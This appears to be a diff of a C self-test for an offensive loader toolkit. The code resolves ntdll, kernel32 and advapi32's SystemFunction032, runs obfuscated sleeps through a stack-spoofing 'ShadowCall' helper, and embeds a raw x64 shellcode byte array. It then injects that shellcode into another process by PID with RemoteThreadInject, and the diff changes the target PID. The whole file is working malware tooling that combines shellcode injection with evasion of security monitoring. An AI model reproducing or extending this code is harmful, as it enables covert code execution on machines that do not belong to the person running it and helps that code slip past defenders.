@@ -6,40 +6,42 @@
 #include "SleepObf.h"
 #include "StackSpoof.h"
 #include "Inject.h"
-#include "Memory.h"
 
-int Test() {
+int Test(VOID) {
     int failed = 0;
 
-    printf("[1] ntdll base: 0x%p\n", (void*)pNtdll);
+    printf("[1] ntdll base: 0x%p\n", (PVOID)pNtdll);
     if (!pNtdll) {
         printf("    FAIL: ntdll not found\n");
         failed = 1;
     }
 
-    printf("[2] kernel32 base: 0x%p\n", (void*)pKernel32);
+    printf("[2] kernel32 base: 0x%p\n", (PVOID)pKernel32);
     if (!pKernel32) {
         printf("    FAIL: kernel32 not found\n");
         failed = 1;
     }
 
-    uint8_t* ntReadFile = GetFuncAddrByName(pNtdll, "NtReadFile");
-    printf("[3] NtReadFile address: 0x%p\n", (void*)ntReadFile);
+    printf("[3] advapi32 base: 0x%p, SystemFunction032: 0x%p\n", (PVOID)pAdvapi32, (PVOID)API.SystemFunction032);
+    if (!pAdvapi32 || !API.SystemFunction032) {
+        printf("    FAIL: advapi32/SystemFunction032 not resolved\n");
+        failed = 1;
+    }
+
+    PVOID ntReadFile = GetFuncAddrByName(pNtdll, "NtReadFile");
+    printf("[4] NtReadFile address: 0x%p\n", ntReadFile);
     if (!ntReadFile) {
         printf("    FAIL: export not found\n");
         failed = 1;
     }
 
-
-
-    for (uint32_t i = 0; i < 3; i++) {
-        printf("Sleep loop %d\n", i + 1);
+    for (DWORD i = 0; i < 3; i++) {
+        printf("Sleep loop %lu\n", i + 1);
         Parameter p = { 1, { 1000 } };
-        ShadowCall((uint8_t*)SleepObf, &p);
+        ShadowCall((PVOID)SleepObf, &p);
     }
 
-
-    unsigned char buf[] =
+    BYTE buf[] =
         "\xfc\x48\x81\xe4\xf0\xff\xff\xff\xe8\xcc\x00\x00\x00\x41"
         "\x51\x41\x50\x52\x48\x31\xd2\x51\x65\x48\x8b\x52\x60\x56"
         "\x48\x8b\x52\x18\x48\x8b\x52\x20\x48\x0f\xb7\x4a\x4a\x4d"
@@ -64,13 +66,12 @@ int Test() {
         "\xbd\x9d\xff\xd5\x48\x83\xc4\x28\x3c\x06\x7c\x0a\x80\xfb"
         "\xe0\x75\x05\xbb\x47\x13\x72\x6f\x6a\x00\x59\x41\x89\xda"
         "\xff\xd5";
- 
 
     ShellCode sc = { 0 };
     sc.code = buf;
     sc.len = sizeof(buf);
 
-    RemoteThreadInject(844, &sc);//测试用 pid
+    RemoteThreadInject(13828, &sc); /* 测试用 pid */
 
     printf("SELFTEST: %s\n", failed ? "FAILED" : "PASSED");
     return failed ? 1 : 0;
